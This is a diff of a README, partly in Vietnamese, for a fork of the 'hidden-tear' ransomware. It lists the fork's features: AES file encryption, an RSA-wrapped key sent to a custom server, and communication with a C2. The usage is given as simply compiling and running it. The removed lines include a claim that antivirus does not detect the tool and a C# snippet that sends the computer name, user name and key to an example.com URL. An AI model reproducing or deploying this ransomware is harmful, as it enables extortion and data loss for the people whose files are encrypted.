@@ -5,34 +5,19 @@
         | | | | | (_| | (_| |  __/ | | | | ||  __/ (_| | |   
         |_| |_|_|\__,_|\__,_|\___|_| |_|  \__\___|\__,_|_|   
                                                      
-It's a ransomware-like file crypter sample which can be modified for specific purposes. 
+Bản này tôi copy src từ bản gốc: https://github.com/goliate/hidden-tear
 
-**Features**
+**Tính năng**
 * Uses AES algorithm to encrypt files.
-* Sends encryption key to a server.
-* Encrypted files can be decrypt in decrypter program with encryption key.
-* Creates a text file in Desktop with given message.
+* Mã hóa khóa AES bằng RSA và gửi về server tùy chỉnh.
+* Có thể giao tiếp với c2 caldera.
+* Có thể tùy chỉnh thư mục lưu output/ciphertext qua src code.
 * Small file size (12 KB)
-* Doesn't detected to antivirus programs (15/08/2015) http://nodistribute.com/result/6a4jDwi83Fzt
 
-**Demonstration Video**
 
-https://www.youtube.com/watch?v=LtiRISepIfs
+**Cách dùng**
+Compile rồi sử dụng thôi.
 
-**Usage**
-
-* You need to have a web server which supports scripting languages like php,python etc. Change this line with your URL. (You better use Https connection to avoid eavesdropping)
-
-  `string targetURL = "https://www.example.com/hidden-tear/write.php?info=";`
-
-* The script should writes the GET parameter to a text file. Sending process running in `SendPassword()` function
-
-  ```
-  string info = computerName + "-" + userName + " " + password;
-  var fullUrl = targetURL + info;
-  var conent = new System.Net.WebClient().DownloadString(fullUrl);
-  
-  ```
 * Target file extensions can be change. Default list:
 
 ```
